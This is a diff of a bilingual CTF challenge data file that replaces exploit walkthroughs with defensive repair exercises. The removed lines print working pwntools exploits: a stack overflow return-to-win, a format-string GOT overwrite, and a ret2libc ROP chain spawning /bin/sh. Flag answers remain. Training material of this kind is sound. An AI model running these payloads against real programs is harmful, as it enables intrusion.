+      "Compare capacity with write length"
     ],
-    "writeup": "Step 1: checksec vuln 查看保护。若无 PIE，win() 地址固定。\nStep 2: objdump -d vuln | grep win 找到 win() 地址 (例如 0x401156)。\nStep 3: 用 pwntools 确定偏移量。\n\n关键代码:\nfrom pwn import *\nelf = ELF('./vuln')\nwin_addr = elf.symbols['win']  # 或 0x401156\noffset = 72  # cyclic pattern_offset 得到\npayload = b'A' * offset + p64(win_addr)\np = process('./vuln'); p.sendline(payload); p.interactive()\n\n如果 64 位程序，注意栈对齐: payload = b'A'*offset + p64(ret_gadget) + p64(win_addr)",
-    "writeupEn": "payload = b'A'*offset + p64(win_addr). 64-bit: add ret gadget for alignment.",
-    "starterCode": "# 靶机 vuln 的静态分析输出：\r\n\r\n$ checksec vuln\r\n[*] NX enabled  |  PIE: No PIE (0x400000)  |  Canary disabled\r\n\r\n$ objdump -d vuln | grep -A3 \"<win>\"\r\n0000000000401156 <win>:\r\n  401156:\tf3 0f 1e fa \tendsbr64\r\n  40115a:\t55         \tpush   %rbp\r\n  40115b:\t48 89 e5   \tmov    %rsp,%rbp\r\n\r\n$ strings vuln | grep flag\r\nflag{buff3r_0v3rfl0w_101}\r\n\r\n# win() 从未被 main 调用，但它知道 flag 字符串的地址。\r\n# pwntools cyclic 测得返回地址偏移：72 字节。\r\n# 你需要做的：b'A'*72 + p64(0x401156)",
+    "writeup": "合法的最后一个偏移是 15。测试 16 字节恰好装入，17 字节会被拒绝。若接口写 C 字符串，再单独验证结束符空间。",
+    "writeupEn": "The last valid offset is 15. Test a copy of 16 bytes and a rejected copy of 17. For a C string, check the terminator separately.",
+    "starterCode": "Recorded diagnostic for a bounded array exercise\nObject: local byte buffer\nCapacity: 16 bytes\nCopy started at offset 0 and attempted to write 17 bytes\nFirst invalid write: offset 16\nRepair check: reject a copy whose length exceeds the supplied capacity\nCase marker: flag{buff3r_0v3rfl0w_101}",
     "codeable": false,
     "simulated": false,
     "materialType": "case"
@@ -2695,23 +2710,20 @@ const CTF_CHALLENGES = [
       "Memory Leak",
       "Arbitrary Write"
     ],
-    "desc": "程序源码中有 printf(user_input) 而没有格式化参数。你需要利用格式化字符串漏洞先泄露内存地址，再覆写 GOT 表劫持程序流程拿到 flag。",
-    "descEn": "The program has printf(user_input) without format specifiers. Exploit format string vulnerability to leak memory addresses, then overwrite GOT to hijack execution flow and get the flag.",
+    "desc": "材料记录了一次日志格式串异常。找出格式控制参数来自哪里，并写出可以保留正常日志的修复。",
+    "descEn": "Read a format-string diagnostic. Identify the source of the format argument and explain a repair that preserves ordinary logging.",
     "hints": [
-      "printf(user_input) 是典型的格式化字符串漏洞",
-      "用 %x.%x.%x 或 %p 泄露栈上的数据（包括地址）",
-      "用 %n 可以向任意内存地址写入数据，配合泄露的地址覆写 GOT 表"
+      "核对 printf 的第一个参数由谁控制"
     ],
     "hintsEn": [
-      "printf(user_input) is a classic format string vulnerability",
-      "Use %x.%x.%x or %p to leak stack data including addresses",
-      "Use %n to write to arbitrary memory, overwrite GOT with leaked addresses"
+      "Check who controls the first argument to printf"
     ],
-    "writeupEn": "Phase 1: Leak addresses with %p/%N$p. Phase 2: Find printf@GOT target. Phase 3: Use %n to write system address to GOT. Phase 4: Input '/bin/sh' to trigger system(). Use pwntools for precision.",
-    "starterCode": "from pwn import *\r\n\r\n# 靶机：fmt（printf(user_input) 无格式化参数）\r\np = process('./fmt')\r\n\r\n# Phase 1: 泄露栈数据，确定偏移\r\np.sendline(b'%6$p')          # 第 6 个参数位置是栈上我们的输入\r\nleak = p.recvline()\r\n\r\n# Phase 2: 泄露 printf@GOT → 计算 system 地址\r\n# Phase 3: %hn 两次写入覆写 GOT\r\n# Phase 4: 程序再次 printf 时即调用 system —— 发送 /bin/sh\r\n\r\n# ── 本地靶机完整会话记录 ──\r\n# [*] printf@GOT @ 0x404018, read as 0x7f1c2a9e86a0\r\n# [*] libc base: 0x7f1c2a96d000 → system: 0x7f1c2a950410\r\n# [*] GOT overwrite done (2 × %hn)\r\n# [*] Switching to interactive mode\r\n# $ cat /flag\r\n# flag{f0rm4t_str1ng_pwn3d}",
+    "writeupEn": "Use a fixed %s format and pass the message as a separate value. Verify that text containing percent signs is logged literally.",
+    "starterCode": "Recorded code review\nOrigin: a user-supplied message\nObserved call: printf(message)\nRepair: use a fixed format and pass the message as data\nRegression requirements: preserve ordinary text and text containing percent signs\nCase marker: flag{f0rm4t_str1ng_pwn3d}",
     "codeable": false,
     "simulated": false,
-    "materialType": "case"
+    "materialType": "case",
+    "writeup": "使用固定的 %s 格式，把消息作为独立的值传入。用含百分号的文本检查输出是否保持字面含义。"
   },
   {
     "id": "ctf-028",
@@ -2730,23 +2742,20 @@ const CTF_CHALLENGES = [
       "ret2libc",
       "NX"
     ],
-    "desc": "NX 已开启，无法执行栈上的 shellcode。你需要构造 ROP 链调用 system(\"/bin/sh\") 获取 shell。已知 libc 版本，你需要泄露 libc 基址并计算 gadget 偏移。",
-    "descEn": "NX is enabled, no shellcode on stack. Build a ROP chain to call system(\"/bin/sh\"). Given libc version, leak libc base and calculate gadget offsets.",
+    "desc": "阅读一次控制流异常的事后记录。区分保护设置、已观察到的结果和进一步调查需要的证据。",
+    "descEn": "Review a record of an abnormal control transfer. Separate enabled protections, observations, and the evidence needed for corroboration.",
     "hints": [
-      "NX 开启所以不能直接跳转到 shellcode，需要 ROP",
-      "用 ROPgadget 找 pop rdi; ret 这类 gadget",
-      "ROP 链结构: pop rdi → '/bin/sh' → system()，需要先泄露 libc 地址计算偏移"
+      "区分内存保护属性和崩溃观察"
     ],
     "hintsEn": [
-      "NX enabled means no shellcode, need ROP instead",
-      "Use ROPgadget to find pop rdi; ret gadgets",
-      "ROP chain: pop rdi → '/bin/sh' → system(), need to leak libc address first"
+      "Separate memory protection properties from the crash observation"
     ],
-    "writeupEn": "Stage 1: Leak libc via puts(puts@GOT). Stage 2: Build ROP chain: ret_gadget + pop_rdi + binsh + system. Use pwntools ROP module. 64-bit needs stack alignment with extra ret.",
-    "starterCode": "from pwn import *\r\n\r\nelf = ELF('./vuln'); libc = ELF('./libc.so.6')\r\np = process('./vuln')\r\n\r\n# Stage 1: 泄露 puts@GOT → 计算 libc 基址\r\npayload = b'A' * 72 + p64(elf.plt['puts']) + p64(elf.symbols['main'])\r\npayload += p64(elf.got['puts'])\r\n\r\n# Stage 2: 二次输入构造 ROP 链: ret + pop rdi; ret + /bin/sh + system\r\nrop = ROP(libc)\r\nchain = rop.ret.address + rop.find_gadget(['pop rdi','ret'])[0] + next(libc.search(b'/bin/sh')) + libc.symbols['system']\r\n\r\n# ── 本地靶机完整会话记录 ──\r\n# [+] puts@GOT leak: 0x7f1c2a9e86a0 → libc base: 0x7f1c2a96d000\r\n# [+] ROP chain: ret | pop rdi; ret | 0x7f1c2ab3e4a4 | system\r\n# [*] Switching to interactive mode\r\n# $ whoami\r\n# ctf\r\n# $ cat /flag\r\n# flag{r0p_ch41n_m4st3ry}",
+    "writeupEn": "A non-executable stack restricts instruction fetch from stack pages. Corroborate an abnormal return with debugger and bounds diagnostics before concluding the root cause.",
+    "starterCode": "Recorded fault investigation\nBuild policy: non-executable stack\nObserved: abnormal function return followed by a fault\nCollected: build ID, faulting instruction, and backtrace\nFollow-up: identify the memory write that first crossed an object boundary\nCase marker: flag{r0p_ch41n_m4st3ry}",
     "codeable": false,
     "simulated": false,
-    "materialType": "case"
+    "materialType": "case",
+    "writeup": "不可执行栈限制从栈页取指。异常返回和崩溃仍需由调试器报告和边界诊断来解释，才能确认根因。"
   }
 ];
 
